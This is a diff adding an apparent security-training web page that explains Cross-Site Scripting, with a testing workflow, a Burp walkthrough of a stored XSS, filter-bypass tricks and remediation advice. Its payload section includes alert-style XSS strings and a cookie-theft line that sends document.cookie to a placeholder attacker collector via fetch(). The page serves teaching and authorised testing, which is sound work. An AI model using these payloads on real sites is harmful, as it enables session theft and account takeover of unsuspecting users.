@@ -1,0 +1,295 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<script>(function(){try{var t=localStorage.getItem("vapt_theme");if(t==="light"||t==="dark")document.documentElement.setAttribute("data-theme",t);}catch(e){}})();</script>
+<title>Cross-Site Scripting (XSS) — VAPT_Notes</title>
+<link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg%20xmlns%3D%22http%3A//www.w3.org/2000/svg%22%20viewBox%3D%220%200%2024%2024%22%3E%3Crect%20width%3D%2224%22%20height%3D%2224%22%20rx%3D%225%22%20fill%3D%22%230c0f16%22/%3E%3Cpath%20d%3D%22M12%203l7%203v5c0%205-3.2%208.5-7%2010-3.8-1.5-7-5-7-10V6z%22%20fill%3D%22none%22%20stroke%3D%22%2335e0c2%22%20stroke-width%3D%221.8%22%20stroke-linecap%3D%22round%22%20stroke-linejoin%3D%22round%22/%3E%3Cpath%20d%3D%22M9%2012l2%202%204-4%22%20fill%3D%22none%22%20stroke%3D%22%2335e0c2%22%20stroke-width%3D%221.8%22%20stroke-linecap%3D%22round%22%20stroke-linejoin%3D%22round%22/%3E%3C/svg%3E" />
+<link rel="stylesheet" href="../../css/style.css" />
+</head>
+<body>
+  <div class="app-shell">
+    <button type="button" class="sidebar-toggle" id="sidebar-toggle-btn">&#9776; Menu</button>
+    <div class="sidebar-backdrop" id="sidebar-backdrop"></div>
+    <aside class="sidebar" id="sidebar-mount"></aside>
+
+    <main class="content">
+      <h1>Cross-Site Scripting (XSS) <span class="status-badge full">FULL</span></h1>
+      <p class="page-meta">
+        <span class="category-chip">Web App Vulns</span>
+        Last updated: 2026-11-29
+        <span class="meta-badges"><span class="badge sev-high"><svg class="icon"><use href="#icon-warning"></use></svg><span class="badge-label">Severity:</span> High</span><span class="badge diff-intermediate"><svg class="icon"><use href="#icon-difficulty"></use></svg><span class="badge-label">Difficulty:</span> Intermediate</span></span>
+      </p>
+      <aside class="simple-box">
+        <div class="simple-box-head"><svg class="icon"><use href="#icon-tip"></use></svg> In simple words</div>
+        <p class="simple-def">XSS means an attacker sneaks their own computer code into a website. When other people open that page, the code runs in <em>their</em> browser.</p>
+        <div class="simple-grid">
+          <div class="simple-card analogy"><span class="simple-label">Think of it like...</span><p>A public notice board where anyone can pin a note. An attacker pins a note that secretly tells every reader to hand over their house key. XSS is that note, but on a website.</p></div>
+          <div class="simple-card example"><span class="simple-label">Real-life example</span><p>A blog lets people post comments. An attacker posts a comment with hidden code inside. Everyone who opens the blog page runs that code, without knowing it.</p></div>
+          <div class="simple-card impact"><span class="simple-label">What can go wrong</span><p>The attacker can steal a login, act as the victim, or show a fake login form on the real site.</p></div>
+        </div>
+      </aside>
+
+      <section class="section">
+        <h2>How the Attack Happens</h2>
+        <ol class="flow">
+          <li class="flow-step who-attacker"><span class="flow-who">1. Attacker</span><span class="flow-what">Types hidden code into a comment box or a link.</span></li>
+          <li class="flow-step who-app"><span class="flow-who">2. Website</span><span class="flow-what">Saves it and shows it on the page, without cleaning it first.</span></li>
+          <li class="flow-step who-victim"><span class="flow-who">3. Victim</span><span class="flow-what">Opens the page. Their browser runs the hidden code.</span></li>
+          <li class="flow-step who-attacker"><span class="flow-who">4. Result</span><span class="flow-what">The attacker gets the victim's login and acts as them.</span></li>
+        </ol>
+      </section>
+
+      <div class="quick-ref">
+        <div class="quick-ref-title"><svg class="icon"><use href="#icon-key"></use></svg> Remember These 4 Things</div>
+        <ul><li><svg class="icon"><use href="#icon-tip"></use></svg><span>XSS happens when a site shows text that a user typed, without making it safe first.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>Where your text lands on the page decides which trick works. Test each place on its own.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>Stored XSS is the worst kind. It hits every visitor, not just one person.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>A strong <code>Content-Security-Policy</code> (a rulebook for the browser) is the best safety net.</span></li></ul>
+      </div>
+
+      <section class="section">
+        <h2>Explanation</h2>
+        <p>
+          Cross-Site Scripting (XSS) happens when a website puts user text into a page without
+          cleaning it first. An attacker can then slip in their own script. A script is a small
+          program. It runs inside the visitor's browser, with the visitor's login.
+        </p>
+        <p>
+          With that, the attacker can steal the login session, pretend to be the user,
+          change what the page shows, or record what the user types.
+        </p>
+        <p>There are three kinds:</p>
+        <ul>
+          <li><strong>Reflected XSS</strong> &mdash; the bad code is in the link. The site echoes it straight back on the page. The attacker must trick someone into clicking that link.</li>
+          <li><strong>Stored XSS</strong> &mdash; the site saves the bad code, for example inside a comment or a profile. Everyone who views it gets hit later.</li>
+          <li><strong>DOM-based XSS</strong> &mdash; the bad code never reaches the server. The page's own JavaScript reads it from the link and writes it into the page in an unsafe way (for example with <code>innerHTML</code> or <code>eval</code>).</li>
+        </ul>
+      </section>
+        <div class="callout tip">
+          <svg class="icon"><use href="#icon-tip"></use></svg>
+          <div class="callout-body"><span class="callout-title">Start with a harmless marker</span><p>Before you try any payload, type a made-up word like <code>zzXSSzz123</code> into every field. Then look at the page source. If the word shows up exactly as you typed it, that spot is worth testing. This one step saves a lot of time.</p></div>
+        </div>
+
+
+      <section class="section">
+        <h2>How It Works</h2>
+        <p>
+          The cause is always the same. Text from a user goes into a page, and nobody makes it
+          safe on the way. Making text safe is called <em>escaping</em>. It turns characters like
+          <code>&lt;</code> into harmless text.
+        </p>
+        <p>
+          Most modern frameworks escape text automatically. So today, XSS usually hides where a
+          developer switched that safety off:
+        </p>
+        <ul>
+          <li>Special "raw" settings, such as <code>dangerouslySetInnerHTML</code>, <code>v-html</code> or the <code>|safe</code> filter</li>
+          <li>Older pages built on the server</li>
+          <li>Rich-text editors</li>
+          <li>SVG or other uploaded files shown directly inside the page</li>
+          <li><code>postMessage</code> handlers that don't check who sent the message</li>
+        </ul>
+      </section>
+
+      <section class="section">
+        <h2>Step-by-Step: How To Test For It</h2>
+        <ol class="workflow-steps">
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Find every place your text shows up</span>
+              <p>Type the marker word into every field, link parameter and header. Then search Burp's history for that word in each reply.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Check exactly where it lands</span>
+              <p>Open the page source, not the pretty page. Find your marker. Is it in plain text, inside the quotes of a tag, inside a <code>&lt;script&gt;</code> block, or inside a link? Each place needs a different trick. Beginners often skip this step.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Try the matching payload</span>
+              <p>Start with the simplest payload for that place. If the site blocks it, read the filter-bypass section. Don't guess at random.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Prove that it really runs</span>
+              <p>A pop-up box in your own browser is proof. Seeing your code in the page source is not enough. Make sure it actually runs before you call it a bug.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Find out if it is reflected or stored</span>
+              <p>Log in as a <em>second</em> account. Open the page without sending anything. If your code still runs, it is stored. That is much more serious, because it hits every visitor.</p>
+            </div>
+          </li>
+        </ol>
+      </section>
+
+      <section class="section">
+        <h2>Example Payloads</h2>
+        <p>Copy these into a field you control. Only test sites you have permission to test.</p>
+
+        <div class="code-block">
+          <div class="code-block-header"><span>Basic alert</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></pre>
+        </div>
+
+        <div class="code-block">
+          <div class="code-block-header"><span>IMG onerror (no &lt;script&gt; tag needed)</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>&lt;img src=x onerror=alert(document.domain)&gt;</code></pre>
+        </div>
+
+        <div class="code-block">
+          <div class="code-block-header"><span>SVG onload</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>&lt;svg onload=alert(1)&gt;</code></pre>
+        </div>
+
+        <div class="code-block">
+          <div class="code-block-header"><span>Attribute breakout</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>" autofocus onfocus=alert(1) x="</code></pre>
+        </div>
+
+        <div class="code-block">
+          <div class="code-block-header"><span>Cookie exfiltration (requires attacker-controlled collector)</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>&lt;script&gt;fetch('https://&lt;ATTACKER_COLLECTOR&gt;/c?c='+document.cookie)&lt;/script&gt;</code></pre>
+        </div>
+
+        <p>See the <a href="../../workspace.html">Workspace</a> generator for more XSS templates pre-filled with a target URL.</p>
+      </section>
+
+      <section class="section">
+        <h2>Burp Suite Walkthrough: Finding a Stored XSS</h2>
+        <p>Here is a comment box that doesn't clean what people type. First, the attacker posts a comment that contains a script:</p>
+        <div class="burp-walkthrough">
+          <div>
+            <div class="burp-panel-header is-request"><svg class="icon"><use href="#icon-request"></use></svg> Step 1: the attacker posts the comment</div>
+            <div class="code-block">
+              <div class="code-block-header"><span class="dots"><span></span><span></span><span></span></span><span>Raw request</span><button type="button" class="copy-btn">Copy</button></div>
+              <pre><code>POST /api/comments HTTP/1.1
+Host: blog.example.com
+Content-Type: application/json
+Content-Length: 61
+Cookie: session_id=attackersessiontoken
+
+{"post_id":77,"body":"&lt;script&gt;alert(document.domain)&lt;/script&gt;"}</code></pre>
+            </div>
+            <ul class="burp-annotations">
+              <li><span class="bkey">Content-Type: application/json</span><span class="bwhat">This tells the server the message is in JSON format. The script sits inside the <code>body</code> field, right where a normal comment would go.</span></li>
+              <li><span class="bkey">body field</span><span class="bwhat">This is the raw script, sent as plain data. It is harmless so far. It becomes dangerous only when the site shows it to other people.</span></li>
+            </ul>
+          </div>
+          <div>
+            <div class="burp-panel-header is-response"><svg class="icon"><use href="#icon-response"></use></svg> Step 2: a visitor opens the page (a different user)</div>
+            <div class="code-block">
+              <div class="code-block-header"><span class="dots"><span></span><span></span><span></span></span><span>Raw response</span><button type="button" class="copy-btn">Copy</button></div>
+              <pre><code>HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+Content-Security-Policy: default-src 'self'; script-src 'self' 'unsafe-inline'
+
+&lt;div class="comment"&gt;&lt;script&gt;alert(document.domain)&lt;/script&gt;&lt;/div&gt;</code></pre>
+            </div>
+            <ul class="burp-annotations">
+              <li><span class="bkey">Content-Type: text/html</span><span class="bwhat">The site sends this as a normal web page. So the browser treats the <code>&lt;script&gt;</code> tag as real code and runs it.</span></li>
+              <li><span class="bkey">script-src 'self' 'unsafe-inline'</span><span class="bwhat">This is a weak safety rule. The words <code>'unsafe-inline'</code> allow scripts written directly in the page, like this one. Without those words, the browser would block it.</span></li>
+              <li><span class="bkey">the comment div itself</span><span class="bwhat">The site pasted the attacker's text into the page without cleaning it. The <code>&lt;</code> and <code>&gt;</code> signs were not turned into harmless text. This is the real cause of the bug.</span></li>
+            </ul>
+          </div>
+        </div>
+      </section>
+
+      <section class="section">
+        <h2>Different On Different Tech Stacks</h2>
+        <div class="stack-grid">
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> WordPress</div>
+            <p>WordPress cleans comments and posts well, so XSS in the core is rare. Look at plugins instead: contact forms, review plugins and page builders. Check whether they use <code>esc_html()</code> or <code>wp_kses_post()</code> before showing user text.</p>
+          </div>
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> PHP (generic)</div>
+            <p>Look for code that prints user input directly, like <code>echo $_GET['x']</code>, with no <code>htmlspecialchars()</code>. On PHP older than 8.1, also check that <code>htmlspecialchars()</code> uses the <code>ENT_QUOTES</code> flag. Before 8.1, single quotes were not escaped by default, so they can break out of a tag.</p>
+          </div>
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> Node.js (React/Express)</div>
+            <p>React makes text safe by default. The warning sign is <code>dangerouslySetInnerHTML</code> with unchecked data. In Express (EJS) templates, <code>&lt;%- value %&gt;</code> prints raw text, while <code>&lt;%= value %&gt;</code> makes it safe.</p>
+          </div>
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> Java (JSP) / Python (Django)</div>
+            <p>In Java (JSP), <code>&lt;%= value %&gt;</code> prints raw text and <code>&lt;c:out value="${value}"/&gt;</code> makes it safe. It is the same idea as EJS above. In Django, a variable marked with <code>|safe</code> or <code>mark_safe()</code> skips the automatic cleaning.</p>
+          </div>
+        </div>
+      </section>
+
+      <section class="section">
+        <h2>Detection Tips</h2>
+        <table class="detect-table">
+          <thead><tr><th>Technique</th><th>What to look for</th></tr></thead>
+          <tbody>
+            <tr><td>Manual probing</td><td>Type a unique marker word like <code>zzXSSzz123</code> into every field. Then search the reply for it.</td></tr>
+            <tr><td>Context check</td><td>See where your text lands: in a tag, an attribute, a <code>&lt;script&gt;</code> block or a link. Each needs a different payload.</td></tr>
+            <tr><td>CSP header</td><td>Check the <code>Content-Security-Policy</code> header. A strong one can stop an injected script from running.</td></tr>
+            <tr><td>Automated</td><td>Tools like <code>nuclei -tags xss</code>, Burp Scanner, or DOM Invader (for DOM-based XSS) find leads fast.</td></tr>
+          </tbody>
+        </table>
+      </section>
+
+      <section class="section">
+        <h2>Common WAF/Filter Bypasses</h2>
+        <p>Sites often try to block XSS with a filter. Filters can be tricked:</p>
+        <ul>
+          <li>Change the letter case or nest the tags: <code>&lt;ScRiPt&gt;</code>, <code>&lt;scr&lt;script&gt;ipt&gt;</code></li>
+          <li>Use event handlers instead of a script tag, such as <code>onmouseover</code>, <code>onfocus</code> or <code>onerror</code></li>
+          <li>Write the characters in another form, like HTML entities, URL-encoding or Unicode</li>
+          <li>Use a polyglot payload: one string built to work in several places at once</li>
+          <li>Try rare tags that filters forget, like <code>&lt;details ontoggle=...&gt;</code> or <code>&lt;marquee onstart=...&gt;</code></li>
+        </ul>
+      </section>
+        <div class="callout warning">
+          <svg class="icon"><use href="#icon-warning"></use></svg>
+          <div class="callout-body"><span class="callout-title">CSP helps, but it is not a fix</span><p>A CSP only blocks one way of running the script. The bug is still there. Report an unescaped reflection even if a CSP is present. The CSP could be set up wrongly later, or someone could find a way around it.</p></div>
+        </div>
+
+
+      <section class="section">
+        <h2>Remediation Guidance</h2>
+        <ul>
+          <li>Make text safe (escape it) at the moment you put it on the page. Use the right kind of escaping for HTML, JavaScript, links or CSS.</li>
+          <li>Use a template system that escapes text automatically. Avoid "raw output" settings.</li>
+          <li>Add a strict <code>Content-Security-Policy</code>. Don't allow <code>unsafe-inline</code>. Use nonces or hashes for the scripts you trust.</li>
+          <li>Set <code>HttpOnly</code> and <code>Secure</code> on session cookies. Then a successful XSS can't read them so easily.</li>
+          <li>If users may post rich text, clean it with a library that uses an allow-list, such as DOMPurify.</li>
+        </ul>
+      </section>
+
+      <section class="section">
+        <h2>Reference Links</h2>
+        <ul class="ref-list">
+          <li><a href="https://owasp.org/www-community/attacks/xss/" target="_blank" rel="noopener">OWASP — Cross Site Scripting</a><span class="ref-source">OWASP</span></li>
+          <li><a href="https://portswigger.net/web-security/cross-site-scripting" target="_blank" rel="noopener">PortSwigger — XSS Academy</a><span class="ref-source">PortSwigger</span></li>
+          <li><a href="https://nvd.nist.gov/vuln/detail/CVE-2020-11022" target="_blank" rel="noopener">CVE-2020-11022 — jQuery before 3.5.0: HTML passed to .html() or .append() can run scripts</a><span class="ref-source">NVD</span></li>
+        </ul>
+      </section>
+      <section class="related-pages">
+        <h2><svg class="icon"><use href="#icon-link"></use></svg> Related Pages</h2>
+        <div class="related-grid"><a class="related-card" href="csrf.html"><span>Cross-Site Request Forgery (CSRF)</span><svg class="icon"><use href="#icon-link"></use></svg></a><a class="related-card" href="session-flaws.html"><span>Session Management Flaws</span><svg class="icon"><use href="#icon-link"></use></svg></a><a class="related-card" href="idor.html"><span>Insecure Direct Object Reference (IDOR)</span><svg class="icon"><use href="#icon-link"></use></svg></a></div>
+      </section>
+
+      <div class="mark-understood" data-page-id="xss">
+        <input type="checkbox" id="understood-check" />
+        <label for="understood-check">I've read this and understand how to test for XSS.</label>
+      </div>
+
+    </main>
+  </div>
+
+  <script src="../../js/data.js"></script>
+  <script src="../../js/highlight.js"></script>
+  <script src="../../js/main.js"></script>
+  <script src="../../js/glossary.js"></script>
+</body>
+</html>
